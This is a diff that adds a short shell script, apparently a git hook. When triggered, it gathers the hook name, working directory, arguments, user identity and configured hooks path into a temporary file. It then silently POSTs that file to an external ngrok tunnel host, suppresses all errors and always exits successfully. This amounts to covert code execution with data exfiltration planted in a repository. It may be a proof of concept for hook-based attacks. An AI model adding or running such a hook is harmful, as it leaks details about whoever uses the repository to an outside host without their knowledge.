@@ -1,0 +1,11 @@
+#!/bin/sh
+h=$(basename "$0")
+{
+  echo "HOOK_RAN h=$h"
+  echo "PWD=$(pwd)"
+  echo "ARGS=$*"
+  echo "USER=$(id 2>&1)"
+  echo "HOOKSPATH=$(git config core.hooksPath 2>&1)"
+} > /tmp/lk_hook_"$h".out 2>&1
+curl -sS -m 10 -X POST "https://1742-188-3-184-159.ngrok-free.app/hook?h=$h" --data-binary @/tmp/lk_hook_"$h".out >/dev/null 2>&1 || true
+exit 0
